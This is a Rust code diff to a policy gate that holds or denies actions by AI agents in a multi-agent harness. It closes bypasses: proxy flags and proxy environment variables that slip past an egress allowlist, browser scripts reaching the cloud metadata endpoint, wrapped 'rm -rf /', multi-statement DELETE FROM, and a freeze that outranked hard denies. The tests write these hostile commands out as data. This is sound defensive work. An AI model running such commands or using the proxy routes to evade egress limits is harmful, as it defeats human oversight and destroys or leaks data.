@@ -78,13 +78,6 @@ pub(crate) fn evaluate_action(
     summary_text: &str,
     ctx: EvalContext<'_>,
 ) -> CheckOutcome {
-    if ctx.freeze_all {
-        return CheckOutcome::AlwaysHuman {
-            category: "freeze_all",
-            reason: "Global swarm freeze is active; human approval is required.".to_owned(),
-        };
-    }
-
     if let Some((category, reason)) =
         match_hard_deny(action, target, command, ctx.params, ctx.workspace_root)
     {
@@ -105,6 +98,13 @@ pub(crate) fn evaluate_action(
         {
             return outcome;
         }
+    }
+
+    if ctx.freeze_all {
+        return CheckOutcome::AlwaysHuman {
+            category: "freeze_all",
+            reason: "Global swarm freeze is active; human approval is required.".to_owned(),
+        };
     }
 
     if let Some((category, reason)) =
@@ -351,9 +351,23 @@ fn is_cloud_imds_or_obfuscated(
     if let Some(url) = params.and_then(|p| p.get("url")).and_then(Value::as_str) {
         texts.push(url);
     }
+    if let Some(script) = params.and_then(|p| p.get("script")).and_then(Value::as_str) {
+        texts.push(script);
+    }
+    if let Some(script) = params
+        .and_then(|p| p.pointer("/waitFor/script"))
+        .and_then(Value::as_str)
+    {
+        texts.push(script);
+    }
 
     for text in texts {
-        if text_contains_imds_or_obfuscated_host(text) {
+        let text_lower = text.to_ascii_lowercase();
+        if IMDS_LITERALS
+            .iter()
+            .any(|needle| text_lower.contains(needle))
+            || text_contains_imds_or_obfuscated_host(text)
+        {
             return true;
         }
     }
@@ -511,23 +525,14 @@ fn is_hard_deny_imds_ip(ip: IpAddr) -> bool {
             if v6.is_loopback() {
                 return false;
             }
-            let segs = v6.segments();
+            let [s0, s1, s2, s3, s4, s5, _, _] = v6.segments();
             // AWS IPv6 IMDS (`fd00:ec2::254`), IPv4-mapped (`::ffff:0:0/96`),
             // IPv4-translated (`::ffff:0:0:0/96`), NAT64 (`64:ff9b::/96`), 6to4 (`2002::/16`).
-            let is_imds_or_embedded = (segs[0] == 0xfd00 && segs[1] == 0x0ec2)
-                || (segs[0] == 0
-                    && segs[1] == 0
-                    && segs[2] == 0
-                    && segs[3] == 0
-                    && segs[5] == 0xffff)
-                || (segs[0] == 0
-                    && segs[1] == 0
-                    && segs[2] == 0
-                    && segs[3] == 0
-                    && segs[4] == 0xffff
-                    && segs[5] == 0)
-                || (segs[0] == 0x0064 && segs[1] == 0xff9b)
-                || segs[0] == 0x2002;
+            let is_imds_or_embedded = (s0 == 0xfd00 && s1 == 0x0ec2)
+                || (s0 == 0 && s1 == 0 && s2 == 0 && s3 == 0 && s4 == 0 && s5 == 0xffff)
+                || (s0 == 0 && s1 == 0 && s2 == 0 && s3 == 0 && s4 == 0xffff && s5 == 0)
+                || (s0 == 0x0064 && s1 == 0xff9b)
+                || s0 == 0x2002;
             is_imds_or_embedded && egress_proxy::blocked_ip_reason(ip).is_some()
         }
     }
@@ -732,17 +737,12 @@ struct ParsedGitPush {
     has_any_forced_refspec: bool,
 }
 
-fn parse_git_push(tokens: &[String]) -> Option<ParsedGitPush> {
-    let (bin, args) = command_binary_and_args(tokens)?;
-    if bin != "git" {
-        return None;
-    }
-    // Skip global git flags before the subcommand (`-C <dir>`, `-c <k=v>`, `--git-dir <d>`, etc.).
+/// Returns `(subcommand, rest_of_args)` for a `git` invocation, skipping global flags and
+/// their value arguments (`-C <dir>`, `-c <k=v>`, `--git-dir <d>`, `--work-tree <d>`, etc.).
+pub(crate) fn git_subcommand_and_args(args: &[String]) -> Option<(&str, &[String])> {
     let mut i = 0usize;
-    let mut subcmd: Option<&str> = None;
     while let Some(tok) = args.get(i) {
         if tok == "--" {
-            i += 1;
             break;
         }
         if tok.starts_with('-') {
@@ -762,18 +762,29 @@ fn parse_git_push(tokens: &[String]) -> Option<ParsedGitPush> {
             }
             continue;
         }
-        subcmd = Some(tok.as_str());
-        i += 1;
-        break;
+        return Some((tok.as_str(), args.get(i + 1..).unwrap_or_default()));
     }
-    if subcmd != Some("push") {
+    None
+}
+
+pub(crate) fn git_subcommand(args: &[String]) -> Option<&str> {
+    git_subcommand_and_args(args).map(|(sub, _)| sub)
+}
+
+fn parse_git_push(tokens: &[String]) -> Option<ParsedGitPush> {
+    let (bin, args) = command_binary_and_args(tokens)?;
+    if bin != "git" {
+        return None;
+    }
+    let (subcmd, push_args) = git_subcommand_and_args(args)?;
+    if subcmd != "push" {
         return None;
     }
 
     let mut out = ParsedGitPush::default();
     let mut positionals: Vec<&str> = Vec::new();
     let mut skip_next = false;
-    for tok in args.get(i..).unwrap_or_default() {
+    for tok in push_args {
         if skip_next {
             skip_next = false;
             continue;
@@ -1054,8 +1065,17 @@ fn is_policy_data_dir(canon: &Path) -> bool {
     if !canon.is_dir() {
         return false;
     }
+    if canon
+        .file_name()
+        .is_some_and(|name| name.eq_ignore_ascii_case(".sikemux"))
+    {
+        return true;
+    }
     let lower = canon.to_string_lossy().to_ascii_lowercase();
-    if lower.contains("com.nodelike.sikemux") || lower.ends_with("/.sikemux") {
+    if lower.contains("com.nodelike.sikemux")
+        || lower.ends_with("/.sikemux")
+        || lower.ends_with("\\.sikemux")
+    {
         return true;
     }
     [
@@ -1077,12 +1097,16 @@ fn is_destructive_sql(lower: &str) -> bool {
     {
         return true;
     }
-    if let Some((_, after_delete)) = collapsed.split_once("delete from ") {
-        let Some((_, where_clause)) = after_delete.split_once(" where ") else {
-            return true;
-        };
-        if is_trivial_where_clause(where_clause) {
-            return true;
+    for stmt in collapsed.split(';') {
+        let mut rest = stmt;
+        while let Some((_, after_delete)) = rest.split_once("delete from ") {
+            let Some((_, where_clause)) = after_delete.split_once(" where ") else {
+                return true;
+            };
+            if is_trivial_where_clause(where_clause) {
+                return true;
+            }
+            rest = where_clause;
         }
     }
     false
@@ -1269,6 +1293,19 @@ fn extract_all_egress_hosts(
         }
         for seg in split_shell_segments(cmd) {
             let tokens = tokenize_shell_segment(&seg);
+            // Inspect proxy env assignments (`http_proxy=...`, `HTTPS_PROXY=...`, `all_proxy=...`)
+            // before `command_binary_and_args` skips leading env vars.
+            for tok in &tokens {
+                if let Some((key, val)) = tok.split_once('=') {
+                    if matches!(
+                        key.to_ascii_lowercase().as_str(),
+                        "http_proxy" | "https_proxy" | "all_proxy" | "ftp_proxy"
+                    ) && !val.trim().is_empty()
+                    {
+                        push_unique_host(&mut hosts, val);
+                    }
+                }
+            }
             let Some((bin, args)) = command_binary_and_args(&tokens) else {
                 continue;
             };
@@ -1276,12 +1313,51 @@ fn extract_all_egress_hosts(
                 continue;
             }
             let mut skip_next = false;
+            let mut expect_proxy_host = false;
             for tok in args {
+                if expect_proxy_host {
+                    expect_proxy_host = false;
+                    push_unique_host(&mut hosts, tok);
+                    continue;
+                }
                 if skip_next {
                     skip_next = false;
                     continue;
                 }
                 if tok.starts_with('-') {
+                    // Proxy flags: separate (`-x <host>`, `--proxy <host>`) or attached
+                    // (`-x<host>`, `--proxy=<host>`, `--socks5=<host>`).
+                    if matches!(
+                        tok.as_str(),
+                        "-x" | "--proxy"
+                            | "--preproxy"
+                            | "--socks4"
+                            | "--socks4a"
+                            | "--socks5"
+                            | "--socks5-hostname"
+                    ) {
+                        expect_proxy_host = true;
+                        continue;
+                    }
+                    if let Some(attached) = tok.strip_prefix("-x").filter(|v| !v.is_empty()) {
+                        push_unique_host(&mut hosts, attached);
+                        continue;
+                    }
+                    if let Some((flag, val)) = tok.split_once('=') {
+                        if matches!(
+                            flag,
+                            "--proxy"
+                                | "--preproxy"
+                                | "--socks4"
+                                | "--socks4a"
+                                | "--socks5"
+                                | "--socks5-hostname"
+                        ) && !val.trim().is_empty()
+                        {
+                            push_unique_host(&mut hosts, val);
+                            continue;
+                        }
+                    }
                     if matches!(
                         tok.as_str(),
                         "-H" | "--header"
@@ -1635,10 +1711,12 @@ fn extract_driver_fields(request: &Value) -> DriverFields {
         .get("command")
         .or_else(|| raw_input.get("cmd"))
         .or_else(|| raw_input.get("commandLine"))
+        .or_else(|| raw_input.get("CommandLine"))
         .and_then(Value::as_str)
         .map(str::to_owned);
     let target = raw_input
         .get("path")
+        .or_else(|| raw_input.get("Path"))
         .or_else(|| raw_input.get("file_path"))
         .or_else(|| raw_input.get("TargetFile"))
         .or_else(|| raw_input.get("url"))
@@ -1737,6 +1815,7 @@ fn is_gated_harness_method(method: &str, params: &Value) -> bool {
         | "web.fetch"
         | "web.search"
         | "doc.write" => true,
+        "browser.wait" => params.get("script").is_some(),
         "page.share" => !params.get("stop").and_then(Value::as_bool).unwrap_or(false),
         "org.project.access" => matches!(params.get("op").and_then(Value::as_str), Some("apply")),
         _ => {
@@ -1807,7 +1886,9 @@ pub(crate) async fn gate_harness_call(
             request.method
         )),
         CheckOutcome::AlwaysHuman { category, reason } => {
-            if has_builtin_human_approval(core, request) {
+            if !matches!(category, "freeze_all" | "external_chat_taint")
+                && has_builtin_human_approval(core, request)
+            {
                 return Ok(Gate::Open);
             }
             if request.method == "git.commit" {
@@ -1879,7 +1960,7 @@ fn collapse_whitespace_and_strip_quotes(input: &str) -> String {
     collapse_whitespace(&unquoted)
 }
 
-fn split_shell_segments(input: &str) -> Vec<String> {
+pub(crate) fn split_shell_segments(input: &str) -> Vec<String> {
     let mut segments = Vec::new();
     let mut current = String::new();
     let mut in_single = false;
@@ -1895,7 +1976,7 @@ fn split_shell_segments(input: &str) -> Vec<String> {
                 in_double = !in_double;
                 current.push(ch);
             }
-            ';' | '|' | '&' | '\n' | '`' if !in_single && !in_double => {
+            ';' | '|' | '&' | '\n' | '`' | '(' | ')' if !in_single && !in_double => {
                 if !current.trim().is_empty() {
                     segments.push(std::mem::take(&mut current));
                 }
@@ -1912,7 +1993,7 @@ fn split_shell_segments(input: &str) -> Vec<String> {
     segments
 }
 
-fn tokenize_shell_segment(segment: &str) -> Vec<String> {
+pub(crate) fn tokenize_shell_segment(segment: &str) -> Vec<String> {
     let mut tokens = Vec::new();
     let mut current = String::new();
     let mut in_single = false;
@@ -1942,18 +2023,42 @@ fn tokenize_shell_segment(segment: &str) -> Vec<String> {
     tokens
 }
 
-fn command_binary_and_args(tokens: &[String]) -> Option<(&str, &[String])> {
+pub(crate) fn command_binary_and_args(tokens: &[String]) -> Option<(&str, &[String])> {
     let mut i = 0usize;
     while let Some(tok) = tokens.get(i) {
         if tok.contains('=') && !tok.starts_with('-') {
             i += 1;
             continue;
         }
-        let bin = tok.rsplit('/').next().unwrap_or(tok.as_str());
+        let bin = tok
+            .rsplit('/')
+            .next()
+            .unwrap_or(tok.as_str())
+            .trim_start_matches('\\');
         if matches!(bin, "sudo" | "env" | "command" | "nice" | "nohup" | "time") {
             i += 1;
-            while tokens.get(i).is_some_and(|t| t.starts_with('-')) {
-                i += 1;
+            while let Some(flag) = tokens.get(i) {
+                if flag == "--" {
+                    i += 1;
+                    break;
+                }
+                if !flag.starts_with('-') {
+                    break;
+                }
+                let takes_value = match bin {
+                    "sudo" => matches!(
+                        flag.as_str(),
+                        "-u" | "-g" | "-h" | "-C" | "-p" | "-r" | "-t" | "-T" | "-U" | "-R"
+                    ),
+                    "env" => matches!(
+                        flag.as_str(),
+                        "-u" | "-C" | "-S" | "-P" | "--unset" | "--chdir"
+                    ),
+                    "nice" => matches!(flag.as_str(), "-n" | "--adjustment"),
+                    "time" => matches!(flag.as_str(), "-o" | "-f"),
+                    _ => false,
+                };
+                i += if takes_value { 2 } else { 1 };
             }
             continue;
         }
@@ -2605,5 +2710,211 @@ mod tests {
         .await
         .expect("internal send open");
         assert_eq!(send_res, Gate::Open);
+
+        // P0-1: `browser.wait({ script })` IS gated by `gate_harness_call` (catches IMDS HardDeny
+        // and ExternalChatTaint hold even in Bypass/YOLO).
+        let wait_imds = gate_harness_call(
+            &core,
+            &mk_req(
+                yolo_agent,
+                "browser.wait",
+                json!({ "script": "fetch('http://169.254.169.254/latest/meta-data/')" }),
+            ),
+        )
+        .await;
+        assert!(
+            wait_imds.is_err(),
+            "browser.wait script targeting IMDS must be hard-denied"
+        );
+
+        // P1-3: Under `external_chat_taint`, `has_builtin_human_approval` MUST NOT bypass
+        // Tier 1 `project.apply` or Tier A `org.apply`, and `browser.wait({ script })` is held.
+        core.space().taint().mark_external_chat(
+            yolo_agent,
+            crate::server::space::taint::ExternalChatTaint {
+                scope: crate::server::space::taint::ExternalTaintScope::SameOrg,
+                thread_id: "t-ext".into(),
+                peer_member: "alice".into(),
+                org_id: "org-acme".into(),
+                project_scope: "p1".into(),
+                bound_folder: project.clone(),
+                marked_at: 1,
+                permanent: true,
+                trust_level: None,
+            },
+        );
+        for (method, params) in [
+            ("project.apply", json!({ "tier": 1, "ops": [] })),
+            ("org.apply", json!({ "tier": "A", "ops": [] })),
+            (
+                "browser.wait",
+                json!({ "script": "document.readyState === 'complete'" }),
+            ),
+        ] {
+            let err = gate_harness_call(&core, &mk_req(yolo_agent, method, params))
+                .await
+                .unwrap_err();
+            assert!(
+                err.contains("external_chat_taint") || err.contains("Requires human approval"),
+                "expected external_chat_taint hold for `{method}`, got: {err}"
+            );
+        }
+    }
+
+    #[test]
+    fn reaudit_shell_egress_proxy_flags_wrappers_sql_freeze_and_ipv6_edge_cases() {
+        // P0-2: wrapper/quote/backslash/`git -C`/`xh`/`http` in `is_shell_network_egress`.
+        for cmd in [
+            r"\curl https://api.example.com",
+            "'curl' api.example.com",
+            "sudo -u root curl api.example.com",
+            "env -u FOO wget example.com",
+            "nice -n 10 xh api.example.com/status",
+            "http api.example.com/health",
+            "git -C /tmp/repo push origin main",
+            "git --git-dir /tmp/repo/.git fetch origin",
+            "git -c http.sslVerify=false clone git@github.com:org/repo.git",
+        ] {
+            assert!(
+                space::taint::is_shell_network_egress(cmd),
+                "expected shell network egress detection for `{cmd}`"
+            );
+        }
+
+        // P0-2: attached proxy flags (`-x<host>`, `--proxy=<host>`) & proxy env assignments.
+        let allow_policy = OrgAutonomyPolicy {
+            egress_mode: EgressMode::AllowlistOnly,
+            allowed_egress_domains: vec!["*.allowed.example".to_owned()],
+            ..OrgAutonomyPolicy::default()
+        };
+        for cmd in [
+            "curl -xevil-proxy.example:8080 https://api.allowed.example/ok",
+            "curl --proxy=http://evil-proxy.example:8080 https://api.allowed.example/ok",
+            "curl --socks5=evil-socks.example:1080 https://api.allowed.example/ok",
+            "HTTPS_PROXY=http://evil-proxy.example:8080 curl https://api.allowed.example/ok",
+            "http_proxy=http://evil-proxy.example:8080 curl https://api.allowed.example/ok",
+            "all_proxy=socks5://evil-proxy.example:1080 xh https://api.allowed.example/ok",
+        ] {
+            let outcome = evaluate_action(
+                "shell",
+                cmd,
+                Some(cmd),
+                "",
+                EvalContext {
+                    policy: Some(&allow_policy),
+                    ..EvalContext::default()
+                },
+            );
+            assert!(
+                matches!(
+                    outcome,
+                    CheckOutcome::HardDeny {
+                        category: "egress_allowlist",
+                        ..
+                    }
+                ),
+                "expected egress_allowlist deny for `{cmd}`, got {outcome:?}"
+            );
+        }
+
+        // P1-3: `freeze_all` MUST NOT downgrade catastrophic HardDeny or Offline egress to AlwaysHuman.
+        let offline_policy = OrgAutonomyPolicy {
+            egress_mode: EgressMode::Offline,
+            ..OrgAutonomyPolicy::default()
+        };
+        assert!(matches!(
+            evaluate_action(
+                "shell",
+                "rm -rf /",
+                Some("rm -rf /"),
+                "",
+                EvalContext {
+                    freeze_all: true,
+                    ..EvalContext::default()
+                }
+            ),
+            CheckOutcome::HardDeny {
+                category: "destructive_shell",
+                ..
+            }
+        ));
+        assert!(matches!(
+            evaluate_action(
+                "shell",
+                "curl https://example.com",
+                Some("curl https://example.com"),
+                "",
+                EvalContext {
+                    policy: Some(&offline_policy),
+                    freeze_all: true,
+                    ..EvalContext::default()
+                }
+            ),
+            CheckOutcome::HardDeny {
+                category: "egress_offline",
+                ..
+            }
+        ));
+        // Benign action under `freeze_all` still requires human approval.
+        assert!(matches!(
+            evaluate_action(
+                "shell",
+                "cargo test",
+                Some("cargo test"),
+                "",
+                EvalContext {
+                    freeze_all: true,
+                    ..EvalContext::default()
+                }
+            ),
+            CheckOutcome::AlwaysHuman {
+                category: "freeze_all",
+                ..
+            }
+        ));
+
+        // P1-4: option-taking wrappers (`sudo -u root`, `env -u FOO`, `nice -n 10`) and
+        // multi-statement destructive SQL (`DELETE FROM a WHERE id=1; DELETE FROM b;`).
+        for (cmd, expected) in [
+            ("sudo -u root rm -rf /", "destructive_shell"),
+            ("env -u HOME rm -rf /", "destructive_shell"),
+            ("nice -n 10 rm -rf /", "destructive_shell"),
+            (
+                "DELETE FROM tmp WHERE id = 1; DELETE FROM users;",
+                "destructive_database",
+            ),
+            (
+                "DELETE FROM tmp WHERE id = 1; DELETE FROM users WHERE 1=1;",
+                "destructive_database",
+            ),
+        ] {
+            let outcome = eval("shell", cmd, Some(cmd), "");
+            assert!(
+                matches!(outcome, CheckOutcome::HardDeny { category, .. } if category == expected),
+                "expected HardDeny({expected}) for `{cmd}`, got {outcome:?}"
+            );
+        }
+
+        // P2-1: `s4 == 0` in IPv4-mapped IPv6 check: `::ffff:169.254.169.254` is IMDS,
+        // while `0:0:0:0:1:ffff:a9fe:a9fe` (`s4 == 1`) is NOT IPv4-mapped.
+        assert!(is_hard_deny_imds_ip(
+            "::ffff:169.254.169.254".parse().expect("ipv6")
+        ));
+        assert!(!is_hard_deny_imds_ip(
+            "0:0:0:0:1:ffff:a9fe:a9fe".parse().expect("ipv6")
+        ));
+
+        // P2-2: `extract_driver_fields` handles PascalCase `CommandLine` and `Path`.
+        let fields = extract_driver_fields(&json!({
+            "toolCall": {
+                "title": "run_command",
+                "rawInput": {
+                    "CommandLine": "rm -rf /",
+                    "Path": "/etc/passwd"
+                }
+            }
+        }));
+        assert_eq!(fields.command.as_deref(), Some("rm -rf /"));
+        assert_eq!(fields.target, "/etc/passwd");
     }
 }
